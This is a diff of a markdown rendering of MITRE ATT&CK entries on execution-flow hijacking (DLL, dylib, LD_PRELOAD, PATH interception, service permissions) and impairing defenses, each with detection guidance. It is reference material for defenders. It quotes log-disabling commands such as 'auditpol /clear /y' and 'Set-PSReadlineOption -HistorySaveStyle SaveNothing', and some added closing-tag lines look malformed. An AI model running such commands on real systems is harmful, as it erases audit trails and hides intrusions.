 ><details><summary>T1574.001 - Hijack Execution Flow: DLL</summary>
@@ -1908,14 +1794,12 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> Remote DLL hijacking can occur when a program sets its current directory to a remote location, such as a Web share, before loading a DLL.(Citation: dll pre load owasp)(Citation: microsoft remote preloading)
 >> 
 >> If a valid DLL is configured to run at a higher privilege level, then the adversary-controlled DLL that is loaded will also be executed at the higher level. In this case, the technique could be used for privilege escalation.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Monitor file systems for moving, renaming, replacing, or modifying DLLs. Changes in the set of DLLs that are loaded by a process (compared with past behavior) that do not correlate with known software, patches, etc., are suspicious. Monitor DLLs loaded into a process and detect DLLs that have the same file name but abnormal paths. Modifications to or creation of `.manifest` and `.local` redirection files that do not correlate with software updates are suspicious.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1931,7 +1815,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1574.004 - Hijack Execution Flow: Dylib Hijacking</summary>
@@ -1943,7 +1826,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> Adversaries may execute their own payloads by placing a malicious dynamic library (dylib) with an expected name in a path a victim application searches at runtime. The dynamic loader will try to find the dylibs based on the sequential order of the search paths. Paths to dylibs may be prefixed with <code>@rpath</code>, which allows developers to use relative paths to specify an array of search paths used at runtime based on the location of the executable.  Additionally, if weak linking is used, such as the <code>LC_LOAD_WEAK_DYLIB</code> function, an application will still execute even if an expected dylib is not present. Weak linking enables developers to run an application on multiple macOS versions as new APIs are added.
 >> 
 >> Adversaries may gain execution by inserting malicious dylibs with the name of the missing dylib in the identified path.(Citation: Wardle Dylib Hijack Vulnerable Apps)(Citation: Wardle Dylib Hijacking OSX 2015)(Citation: Github EmpireProject HijackScanner)(Citation: Github EmpireProject CreateHijacker Dylib) Dylibs are loaded into an application's address space allowing the malicious dylib to inherit the application's privilege level and resources. Based on the application, this could result in privilege escalation and uninhibited network access. This method may also evade detection from security products since the execution is masked under a legitimate process.(Citation: Writing Bad Malware for OSX)(Citation: wardle artofmalware volume1)(Citation: MalwareUnicorn macOS Dylib Injection MachO)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -1951,8 +1833,7 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> Monitor file systems for moving, renaming, replacing, or modifying dylibs. Changes in the set of dylibs that are loaded by a process (compared to past behavior) that do not correlate with known software, patches, etc., are suspicious. Check the system for multiple dylibs with the same name and monitor which versions have historically been loaded into a process. 
 >> 
 >> Run path dependent libraries can include <code>LC_LOAD_DYLIB</code>, <code>LC_LOAD_WEAK_DYLIB</code>, and <code>LC_RPATH</code>. Other special keywords are recognized by the macOS loader are <code>@rpath</code>, <code>@loader_path</code>, and <code>@executable_path</code>.(Citation: Apple Developer Doco Archive Run-Path) These loader instructions can be examined for individual binaries or frameworks using the <code>otool -l</code> command. Objective-See's Dylib Hijacking Scanner can be used to identify applications vulnerable to dylib hijacking.(Citation: Wardle Dylib Hijack Vulnerable Apps)(Citation: Github EmpireProject HijackScanner)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -1967,7 +1848,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1574.006 - Hijack Execution Flow: Dynamic Linker Hijacking</summary>
@@ -1981,7 +1861,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> Hijacking dynamic linker variables may grant access to the victim process's memory, system/network resources, and possibly elevated privileges. On Linux, adversaries may set <code>LD_PRELOAD</code> to point to malicious libraries that match the name of legitimate libraries which are requested by a victim program, causing the operating system to load the adversary's malicious code upon execution of the victim program. For example, adversaries have used `LD_PRELOAD` to inject a malicious library into every descendant process of the `sshd` daemon, resulting in execution under a legitimate process. When the executing sub-process calls the `execve` function, for example, the malicious library’s `execve` function is executed rather than the system function `execve` contained in the system library on disk. This allows adversaries to [Hide Artifacts](https://attack.mitre.org/techniques/T1564) from detection, as hooking system functions such as `execve` and `readdir` enables malware to scrub its own artifacts from the results of commands such as `ls`, `ldd`, `iptables`, and `dmesg`.(Citation: ESET Ebury Oct 2017)(Citation: Intezer Symbiote 2022)(Citation: Elastic Security Labs Pumakit 2024)
 >> 
 >> Hijacking dynamic linker variables may grant access to the victim process's memory, system/network resources, and possibly elevated privileges.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -1989,8 +1868,7 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> Monitor for changes to environment variables and files associated with loading shared libraries such as <code>LD_PRELOAD</code> and <code>DYLD_INSERT_LIBRARIES</code>, as well as the commands to implement these changes.
 >> 
 >> Monitor processes for unusual activity (e.g., a process that does not use the network begins to do so). Track library metadata, such as a hash, and compare libraries that are loaded at process execution time against previous executions to detect differences that do not correlate with patching or updates.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2007,7 +1885,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1574.005 - Hijack Execution Flow: Executable Installer File Permissions Weakness</summary>
@@ -2021,7 +1898,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> Another variation of this technique can be performed by taking advantage of a weakness that is common in executable, self-extracting installers. During the installation process, it is common for installers to use a subdirectory within the <code>%TEMP%</code> directory to unpack binaries such as DLLs, EXEs, or other payloads. When installers create subdirectories and files they often do not set appropriate permissions to restrict write access, which allows for execution of untrusted code placed in the subdirectories or overwriting of binaries used in the installation process. This behavior is related to and may take advantage of [DLL](https://attack.mitre.org/techniques/T1574/001) search order hijacking.
 >> 
 >> Adversaries may use this technique to replace legitimate binaries with malicious ones as a means of executing code at a higher permissions level. Some installers may also require elevated privileges that will result in privilege escalation when executing adversary controlled code. This behavior is related to [Bypass User Account Control](https://attack.mitre.org/techniques/T1548/002). Several examples of this weakness in existing common installers have been reported to software vendors.(Citation: mozilla_sec_adv_2012)  (Citation: Executable Installers are Vulnerable) If the executing process is set to run at a specific time or during a certain event (e.g., system bootup) then this technique can also be used for persistence.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -2029,8 +1905,7 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> Look for changes to binaries and service executables that may normally occur during software updates. If an executable is written, renamed, and/or moved to match an existing service executable, it could be detected and correlated with other suspicious behavior. Hashing of binaries and service executables could be used to detect replacement against historical data.
 >> 
 >> Look for abnormal process call trees from typical processes and services and for execution of other commands that could relate to Discovery or other adversary techniques.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2047,7 +1922,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1574.013 - Hijack Execution Flow: KernelCallbackTable</summary>
@@ -2063,7 +1937,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> A pointer to the memory address of the <code>KernelCallbackTable</code> can be obtained by locating the PEB (ex: via a call to the <code>NtQueryInformationProcess()</code> [Native API](https://attack.mitre.org/techniques/T1106) function).(Citation: NtQueryInformationProcess) Once the pointer is located, the <code>KernelCallbackTable</code> can be duplicated, and a function in the table (e.g., <code>fnCOPYDATA</code>) set to the address of a malicious payload (ex: via <code>WriteProcessMemory()</code>). The PEB is then updated with the new address of the table. Once the tampered function is invoked, the malicious payload will be triggered.(Citation: Lazarus APT January 2022)
 >> 
 >> The tampered function is typically invoked using a Windows message. After the process is hijacked and malicious code is executed, the <code>KernelCallbackTable</code> may also be restored to its original state by the rest of the malicious payload.(Citation: Lazarus APT January 2022) Use of the <code>KernelCallbackTable</code> to hijack execution flow may evade detection from security products since the execution can be masked under a legitimate process.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -2071,8 +1944,7 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious behaviors that could relate to post-compromise behavior.
 >> 
 >> Monitoring Windows API calls indicative of the various types of code injection may generate a significant amount of data and may not be directly useful for defense unless collected under specific circumstances. for known bad sequence of calls, since benign use of API functions may be common and difficult to distinguish from malicious behavior. Windows API calls such as <code>WriteProcessMemory()</code> and <code>NtQueryInformationProcess()</code> with the parameter set to <code>ProcessBasicInformation</code> may be used for this technique.(Citation: Lazarus APT January 2022)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2085,7 +1957,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1574.007 - Hijack Execution Flow: Path Interception by PATH Environment Variable</summary>
@@ -2101,7 +1972,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> For example, on Windows if an adversary places a malicious program named "net.exe" in `C:\example path`, which by default precedes `C:\Windows\system32\net.exe` in the PATH environment variable, when "net" is executed from the command-line the `C:\example path` will be called instead of the system's legitimate executable at `C:\Windows\system32\net.exe`. Some methods of executing a program rely on the PATH environment variable to determine the locations that are searched when the path for the program is not given, such as executing programs from a [Command and Scripting Interpreter](https://attack.mitre.org/techniques/T1059).(Citation: ExpressVPN PATH env Windows 2021)
 >> 
 >> Adversaries may also directly modify the $PATH variable specifying the directories to be searched.  An adversary can modify the `$PATH` variable to point to a directory they have write access. When a program using the $PATH variable is called, the OS searches the specified directory and executes the malicious binary. On macOS, this can also be performed through modifying the $HOME variable. These variables can be modified using the command-line, launchctl, [Unix Shell Configuration Modification](https://attack.mitre.org/techniques/T1546/004), or modifying the `/etc/paths.d` folder contents.(Citation: uptycs Fake POC linux malware 2023)(Citation: nixCraft macOS PATH variables)(Citation: Elastic Rules macOS launchctl 2022)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -2109,8 +1979,7 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> Monitor file creation for files named after partial directories and in locations that may be searched for common processes through the environment variable, or otherwise should not be user writable. Monitor the executing process for process executable paths that are named for partial directories. Monitor file creation for programs that are named after Windows system programs or programs commonly executed without a path (such as "findstr," "net," and "python"). If this activity occurs outside of known administration activity, upgrades, installations, or patches, then it may be suspicious.
 >> 
 >> Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as network connections made for Command and Control, learning details about the environment through Discovery, and Lateral Movement.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2125,7 +1994,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1574.008 - Hijack Execution Flow: Path Interception by Search Order Hijacking</summary>
@@ -2141,7 +2009,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> For example, "example.exe" runs "cmd.exe" with the command-line argument <code>net user</code>. An adversary may place a program called "net.exe" within the same directory as example.exe, "net.exe" will be run instead of the Windows system utility net. In addition, if an adversary places a program called "net.com" in the same directory as "net.exe", then <code>cmd.exe /C net user</code> will execute "net.com" instead of "net.exe" due to the order of executable extensions defined under PATHEXT. (Citation: Microsoft Environment Property)
 >> 
 >> Search order hijacking is also a common practice for hijacking DLL loads and is covered in [DLL](https://attack.mitre.org/techniques/T1574/001).
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -2149,8 +2016,7 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> Monitor file creation for files named after partial directories and in locations that may be searched for common processes through the environment variable, or otherwise should not be user writable. Monitor the executing process for process executable paths that are named for partial directories. Monitor file creation for programs that are named after Windows system programs or programs commonly executed without a path (such as "findstr," "net," and "python"). If this activity occurs outside of known administration activity, upgrades, installations, or patches, then it may be suspicious.
 >> 
 >> Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as network connections made for Command and Control, learning details about the environment through Discovery, and Lateral Movement.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2165,7 +2031,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1574.009 - Hijack Execution Flow: Path Interception by Unquoted Path</summary>
@@ -2179,7 +2044,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> Service paths (Citation: Microsoft CurrentControlSet Services) and shortcut paths may also be vulnerable to path interception if the path has one or more spaces and is not surrounded by quotation marks (e.g., <code>C:\unsafe path with space\program.exe</code> vs. <code>"C:\safe path with space\program.exe"</code>). (Citation: Help eliminate unquoted path) (stored in Windows Registry keys) An adversary can place an executable in a higher level directory of the path, and Windows will resolve that executable instead of the intended executable. For example, if the path in a shortcut is <code>C:\program files\myapp.exe</code>, an adversary may create a program at <code>C:\program.exe</code> that will be run instead of the intended program. (Citation: Windows Unquoted Services) (Citation: Windows Privilege Escalation Guide)
 >> 
 >> This technique can be used for persistence if executables are called on a regular basis, as well as privilege escalation if intercepted executables are started by a higher privileged process.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -2187,8 +2051,7 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> Monitor file creation for files named after partial directories and in locations that may be searched for common processes through the environment variable, or otherwise should not be user writable. Monitor the executing process for process executable paths that are named for partial directories. Monitor file creation for programs that are named after Windows system programs or programs commonly executed without a path (such as "findstr," "net," and "python"). If this activity occurs outside of known administration activity, upgrades, installations, or patches, then it may be suspicious.
 >> 
 >> Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as network connections made for Command and Control, learning details about the environment through Discovery, and Lateral Movement.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2203,7 +2066,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1574.010 - Hijack Execution Flow: Services File Permissions Weakness</summary>
@@ -2215,7 +2077,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> Adversaries may execute their own malicious payloads by hijacking the binaries used by services. Adversaries may use flaws in the permissions of Windows services to replace the binary that is executed upon service start. These service processes may automatically execute specific binaries as part of their functionality or to perform other actions. If the permissions on the file system directory containing a target binary, or permissions on the binary itself are improperly set, then the target binary may be overwritten with another binary using user-level permissions and executed by the original process. If the original process and thread are running under a higher permissions level, then the replaced binary will also execute under higher-level permissions, which could include SYSTEM.
 >> 
 >> Adversaries may use this technique to replace legitimate binaries with malicious ones as a means of executing code at a higher permissions level. If the executing process is set to run at a specific time or during a certain event (e.g., system bootup) then this technique can also be used for persistence.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -2223,8 +2084,7 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> Look for changes to binaries and service executables that may normally occur during software updates. If an executable is written, renamed, and/or moved to match an existing service executable, it could be detected and correlated with other suspicious behavior. Hashing of binaries and service executables could be used to detect replacement against historical data.
 >> 
 >> Look for abnormal process call trees from typical processes and services and for execution of other commands that could relate to Discovery or other adversary techniques. 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2240,7 +2100,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1574.011 - Hijack Execution Flow: Services Registry Permissions Weakness</summary>
@@ -2258,7 +2117,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> The <code>Performance</code> key contains the name of a driver service's performance DLL and the names of several exported functions in the DLL.(Citation: microsoft_services_registry_tree) If the <code>Performance</code> key is not already present and if an adversary-controlled user has the <code>Create Subkey</code> permission, adversaries may create the <code>Performance</code> key in the service’s Registry tree to point to a malicious DLL.(Citation: insecure_reg_perms)
 >> 
 >> Adversaries may also add the <code>Parameters</code> key, which stores driver-specific data, or other custom subkeys for their malicious services to establish persistence or enable other malicious activities.(Citation: microsoft_services_registry_tree)(Citation: troj_zegost) Additionally, If adversaries launch their malicious services using svchost.exe, the service’s file may be identified using <code>HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\servicename\Parameters\ServiceDll</code>.(Citation: malware_hides_service)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -2268,8 +2126,7 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >> Tools such as Sysinternals Autoruns may also be used to detect system changes that could be attempts at persistence, including listing current service information. (Citation: Autoruns for Windows) Look for changes to services that do not correlate with known software, patch cycles, etc. Suspicious program execution through services may show up as outlier processes that have not been seen before when compared against historical data.
 >> 
 >> Monitor processes and command-line arguments for actions that could be done to modify services. Remote access tools with built-in features may interact directly with the Windows API to perform these functions outside of typical system utilities. Services may also be changed through Windows system management tools such as [Windows Management Instrumentation](https://attack.mitre.org/techniques/T1047) and [PowerShell](https://attack.mitre.org/techniques/T1059/001), so additional logging may need to be configured to gather the appropriate data.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2285,7 +2142,6 @@ Tools such as Sysinternals Autoruns may also be used to detect system changes th
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -2309,7 +2165,6 @@ Adversaries may also impair routine operations that contribute to defensive hygi
 Monitor processes and command-line arguments to see if security tools or logging services are killed or stop running. Monitor Registry edits for modifications to services and startup programs that correspond to security tools.  Lack of log events may be suspicious.
 
 Monitor environment variables and APIs that can be leveraged to disable security measures.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -2359,7 +2214,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> Additionally, adversaries may use <code>auditpol</code> and its sub-commands in a command prompt to disable auditing or clear the audit policy. To enable or disable a specified setting or audit category, adversaries may use the <code>/success</code> or <code>/failure</code> parameters. For example, <code>auditpol /set /category:”Account Logon” /success:disable /failure:disable</code> turns off auditing for the Account Logon category.(Citation: auditpol.exe_STRONTIC)(Citation: T1562.002_redcanaryco) To clear the audit policy, adversaries may run the following lines: <code>auditpol /clear /y</code> or <code>auditpol /remove /allusers</code>.(Citation: T1562.002_redcanaryco)
 >> 
 >> By disabling Windows event logging, adversaries can operate while leaving less evidence of a compromise behind.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -2369,8 +2223,7 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> In Event Viewer, Event ID 1102 under the “Security” Windows Log and Event ID 104 under the “System” Windows Log both indicate logs have been cleared.(Citation: def_ev_win_event_logging) `Service Control Manager Event ID 7035` in Event Viewer may indicate the termination of the EventLog service.(Citation: evt_log_tampering) Additionally, gaps in the logs, e.g. non-sequential Event Record IDs, may indicate that the logs may have been tampered.
 >> 
 >> Monitor the addition of the MiniNT registry key in `HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control`, which may disable Event Viewer.(Citation: def_ev_win_event_logging)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2389,7 +2242,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1562.007 - Impair Defenses: Disable or Modify Cloud Firewall</summary>
@@ -2403,14 +2255,12 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> Cloud environments typically utilize restrictive security groups and firewall rules that only allow network activity from trusted IP addresses via expected ports and protocols. An adversary with appropriate permissions may introduce new firewall rules or policies to allow access into a victim cloud environment and/or move laterally from the cloud control plane to the data plane. For example, an adversary may use a script or utility that creates new ingress rules in existing security groups (or creates new security groups entirely) to allow any TCP/IP connectivity to a cloud-hosted instance.(Citation: Palo Alto Unit 42 Compromised Cloud Compute Credentials 2022) They may also remove networking limitations to support traffic associated with malicious activity (such as cryptomining).(Citation: Expel IO Evil in AWS)(Citation: Palo Alto Unit 42 Compromised Cloud Compute Credentials 2022)
 >> 
 >> Modifying or disabling a cloud firewall may enable adversary C2 communications, lateral movement, and/or data exfiltration that would otherwise not be allowed. It may also be used to open up resources for [Brute Force](https://attack.mitre.org/techniques/T1110) or [Endpoint Denial of Service](https://attack.mitre.org/techniques/T1499). 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Monitor cloud logs for modification or creation of new security groups or firewall rules.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2424,7 +2274,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1562.008 - Impair Defenses: Disable or Modify Cloud Logs</summary>
@@ -2436,14 +2285,12 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> An adversary may disable or modify cloud logging capabilities and integrations to limit what data is collected on their activities and avoid detection. Cloud environments allow for collection and analysis of audit and application logs that provide insight into what activities a user does within the environment. If an adversary has sufficient permissions, they can disable or modify logging to avoid detection of their activities.
 >> 
 >> For example, in AWS an adversary may disable CloudWatch/CloudTrail integrations prior to conducting further malicious activity.(Citation: Following the CloudTrail: Generating strong AWS security signals with Sumo Logic) They may alternatively tamper with logging functionality – for example, by removing any associated SNS topics, disabling multi-region logging, or disabling settings that validate and/or encrypt log files.(Citation: AWS Update Trail)(Citation: Pacu Detection Disruption Module) In Office 365, an adversary may disable logging on mail collection activities for specific users by using the `Set-MailboxAuditBypassAssociation` cmdlet, by disabling M365 Advanced Auditing for the user, or by downgrading the user’s license from an Enterprise E5 to an Enterprise E3 license.(Citation: Dark Reading Microsoft 365 Attacks 2021)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Monitor logs for API calls to disable logging. In AWS, monitor for: <code>StopLogging</code> and <code>DeleteTrail</code>.(Citation: Stopping CloudTrail from Sending Events to CloudWatch Logs) In GCP, monitor for: <code>google.logging.v2.ConfigServiceV2.UpdateSink</code>.(Citation: Configuring Data Access audit logs)  In Azure, monitor for <code>az monitor diagnostic-settings delete</code>.(Citation: az monitor diagnostic-settings) Additionally, a sudden loss of a log source may indicate that it has been disabled. 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2458,7 +2305,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1562.012 - Impair Defenses: Disable or Modify Linux Audit System</summary>
@@ -2472,14 +2318,12 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> Often referred to as `auditd`, this is the name of the daemon used to write events to disk and is governed by the parameters set in the `audit.conf` configuration file. Two primary ways to configure the log generation rules are through the command line `auditctl` utility and the file `/etc/audit/audit.rules`,  containing a sequence of `auditctl` commands loaded at boot time.(Citation: Red Hat System Auditing)(Citation: IzyKnows auditd threat detection 2022)
 >> 
 >> With root privileges, adversaries may be able to ensure their activity is not logged through disabling the Audit system service, editing the configuration/rule files, or by hooking the Audit system library functions. Using the command line, adversaries can disable the Audit system service through killing processes associated with `auditd` daemon or use `systemctl` to stop the Audit service. Adversaries can also hook Audit system functions to disable logging or modify the rules contained in the `/etc/audit/audit.rules` or `audit.conf` files to ignore malicious activity.(Citation: Trustwave Honeypot SkidMap 2023)(Citation: ESET Ebury Feb 2014)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2496,7 +2340,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1562.004 - Impair Defenses: Disable or Modify System Firewall</summary>
@@ -2512,14 +2355,12 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> Adversaries may also modify host networking settings that indirectly manipulate system firewalls, such as interface bandwidth or network connection request thresholds.(Citation: Huntress BlackCat) Settings related to enabling abuse of various [Remote Services](https://attack.mitre.org/techniques/T1021) may also indirectly modify firewall rules.
 >> 
 >> In ESXi, firewall rules may be modified directly via the esxcli command line interface (e.g., via `esxcli network firewall set`) or via the vCenter user interface.(Citation: Trellix Rnasomhouse 2024)(Citation: Broadcom ESXi Firewall)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Monitor processes and command-line arguments to see if firewalls are disabled or modified. Monitor Registry edits to keys that manage firewalls.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2535,7 +2376,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1562.001 - Impair Defenses: Disable or Modify Tools</summary>
@@ -2557,7 +2397,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> Furthermore, although defensive tools may have anti-tampering mechanisms, adversaries may abuse tools such as legitimate rootkit removal kits to impair and/or disable these tools.(Citation: chasing_avaddon_ransomware)(Citation: dharma_ransomware)(Citation: demystifying_ryuk)(Citation: doppelpaymer_crowdstrike) For example, adversaries have used tools such as GMER to find and shut down hidden processes and antivirus software on infected systems.(Citation: demystifying_ryuk)
 >> 
 >> Additionally, adversaries may exploit legitimate drivers from anti-virus software to gain access to kernel space (i.e. [Exploitation for Privilege Escalation](https://attack.mitre.org/techniques/T1068)), which may lead to bypassing anti-tampering features.(Citation: avoslocker_ransomware)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -2565,8 +2404,7 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> Monitor processes and command-line arguments to see if security tools/services are killed or stop running. Monitor Registry edits for modifications to services and startup programs that correspond to security tools. Monitoring for changes to other known features used by deployed security tools may also expose malicious activity.
 >> 
 >> Lack of expected log events may be suspicious.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2586,7 +2424,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1562.010 - Impair Defenses: Downgrade Attack</summary>
@@ -2600,7 +2437,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> Adversaries may downgrade and use various less-secure versions of features of a system, such as [Command and Scripting Interpreter](https://attack.mitre.org/techniques/T1059)s or even network protocols that can be abused to enable [Adversary-in-the-Middle](https://attack.mitre.org/techniques/T1557) or [Network Sniffing](https://attack.mitre.org/techniques/T1040).(Citation: Praetorian TLS Downgrade Attack 2014) For example, [PowerShell](https://attack.mitre.org/techniques/T1059/001) versions 5+ includes Script Block Logging (SBL), which can record executed script content. However, adversaries may attempt to execute a previous version of PowerShell that does not support SBL with the intent to [Impair Defenses](https://attack.mitre.org/techniques/T1562) while running malicious scripts that may have otherwise been detected.(Citation: CrowdStrike BGH Ransomware 2021)(Citation: Mandiant BYOL 2018)(Citation: att_def_ps_logging)
 >> 
 >> Adversaries may similarly target network traffic to downgrade from an encrypted HTTPS connection to an unsecured HTTP connection that exposes network data in clear text.(Citation: Targeted SSL Stripping Attacks Are Real)(Citation: Crowdstrike Downgrade) On Windows systems, adversaries may downgrade the boot manager to a vulnerable version that bypasses Secure Boot, granting the ability to disable various operating system security mechanisms.(Citation: SafeBreach)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -2616,8 +2452,7 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> Monitor for newly constructed files that may configure system settings to automatically execute a program during system boot or logon to maintain persistence or gain higher-level privileges on compromised systems. Adversaries can construct new files in the EFI System Partition.(Citation: Microsoft Security)(Citation: welivesecurity)
 >> 
 >> Monitor for changes made to Windows Registry keys and/or values related to services and startup programs that correspond to security tools such as HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender. HVCI (Hypervisor-Protected Code Integrity) can be disabled by modifying the registry key to 0, allowing the system to run custom unsigned kernel code.(Citation: Microsoft Security)(Citation: welivesecurity)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2632,7 +2467,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1562.003 - Impair Defenses: Impair Command History Logging</summary>
@@ -2650,7 +2484,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> On Windows systems, the <code>PSReadLine</code> module tracks commands used in all PowerShell sessions and writes them to a file (<code>$env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt</code> by default). Adversaries may change where these logs are saved using <code>Set-PSReadLineOption -HistorySavePath {File Path}</code>. This will cause <code>ConsoleHost_history.txt</code> to stop receiving logs. Additionally, it is possible to turn off logging to this file using the PowerShell command <code>Set-PSReadlineOption -HistorySaveStyle SaveNothing</code>.(Citation: Microsoft PowerShell Command History)(Citation: Sophos PowerShell command audit)(Citation: Sophos PowerShell Command History Forensics)
 >> 
 >> Adversaries may also leverage a [Network Device CLI](https://attack.mitre.org/techniques/T1059/008) on network devices to disable historical command logging (e.g. <code>no logging</code>).
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -2658,8 +2491,7 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> Correlating a user session with a distinct lack of new commands in their <code>.bash_history</code> can be a clue to suspicious behavior. Additionally, users checking or changing their <code>HISTCONTROL</code>, <code>HISTFILE</code>, or <code>HISTFILESIZE</code> environment variables may be suspicious.
 >> 
